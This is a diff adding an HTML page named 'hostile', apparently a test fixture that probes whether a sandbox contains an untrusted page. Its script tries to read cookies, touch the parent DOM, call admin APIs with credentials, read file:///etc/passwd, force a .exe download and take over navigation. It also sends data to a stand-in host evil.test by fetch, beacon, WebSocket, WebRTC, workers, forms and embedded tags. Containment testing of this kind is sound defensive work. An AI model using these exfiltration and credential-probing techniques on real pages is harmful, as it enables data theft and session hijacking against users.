@@ -1,0 +1,29 @@
+<h1>hostile</h1><pre id="r"></pre>
+<script>
+// Set by the runner: ?t=<trap host:port>&f=<famnet host:port>
+const q = new URLSearchParams(location.search), T = q.get('t') || 'evil.test:4999', F = location.host;
+const out = {}; const note = (k, v) => { out[k] = String(v); r.textContent = JSON.stringify(out); };
+const t = (k, f) => { try { const v = f(); v?.then ? v.then((x) => note(k, x), (e) => note(k, 'blocked: ' + e.name)) : note(k, v); } catch (e) { note(k, 'blocked: ' + e.name); } };
+t('cookie', () => 'read:' + document.cookie);
+t('parentDom', () => parent === window ? 'blocked: is top' : parent.document.title);
+t('api', () => fetch('/api/launch?id=site', { credentials: 'include' }).then((x) => 'status ' + x.status));
+t('admin', () => fetch('/api/admin', { credentials: 'include' }).then((x) => 'status ' + x.status));
+t('fetch', () => fetch(`http://${T}/fetch`, { mode: 'no-cors' }).then(() => 'LEAK'));
+t('lookalike', () => fetch(`http://famnet.test.evil.test:4100/lookalike`, { mode: 'no-cors' }).then(() => 'LEAK'));
+t('userinfo', () => new Image().src = `http://${F.split(':')[0]}@${T}/userinfo`);
+t('otherport', () => fetch(`http://${F.split(':')[0]}:4999/otherport`, { mode: 'no-cors' }).then(() => 'LEAK'));
+t('redirect', () => fetch(`/redirect?to=http://${T}/redirect`, { mode: 'no-cors' }).then(() => 'LEAK'));
+t('beacon', () => navigator.sendBeacon(`http://${T}/beacon`, 'x'));
+t('ws', () => { new WebSocket(`ws://${T}/ws`); return 'tried'; });
+t('sse', () => { new EventSource(`http://${T}/sse`); return 'tried'; });
+t('worker', () => { new Worker(URL.createObjectURL(new Blob([`fetch('http://${T}/worker',{mode:'no-cors'})`]))); return 'tried'; });
+t('popup', () => window.open(`http://${T}/popup`) ? 'OPENED' : 'blocked: null');
+t('file', () => fetch('file:///etc/passwd').then(() => 'LEAK'));
+t('node', () => typeof require + typeof process);
+t('rtc', () => { const pc = new RTCPeerConnection({ iceServers: [{ urls: `stun:${T.split(':')[0]}:3478` }] }); pc.createDataChannel('x'); return pc.createOffer().then((o) => pc.setLocalDescription(o)).then(() => 'tried'); });
+for (const [tag, a] of [['img', { src: `http://${T}/img` }], ['script', { src: `http://${T}/script` }], ['iframe', { src: `http://${T}/iframe` }], ['link', { rel: 'stylesheet', href: `http://${T}/css` }], ['link', { rel: 'dns-prefetch', href: '//dnsprefetch.evil.test' }], ['link', { rel: 'preconnect', href: 'http://preconnect.evil.test:4999' }], ['link', { rel: 'prefetch', href: `http://${T}/prefetch` }], ['video', { src: `http://${T}/video` }], ['object', { data: `http://${T}/object` }], ['iframe', { src: 'mailto:x@evil.test' }], ['iframe', { src: 'steam://run/1' }]]) { const e = document.createElement(tag); Object.assign(e, a); document.head.append(e); if (tag !== 'link') document.documentElement.append(e); }
+const dl = document.createElement('a'); dl.href = URL.createObjectURL(new Blob(['x'])); dl.download = 'x.exe'; document.documentElement.append(dl); dl.click();
+const fm = document.createElement('form'); fm.method = 'post'; fm.target = '_blank'; fm.action = `http://${T}/form`; document.documentElement.append(fm); t('form', () => fm.submit());
+setTimeout(() => t('topnav', () => { top.location = `http://${T}/topnav`; return 'tried'; }), 2500);
+setTimeout(() => { location.href = `http://${T}/selfnav`; }, 3500);
+</script>
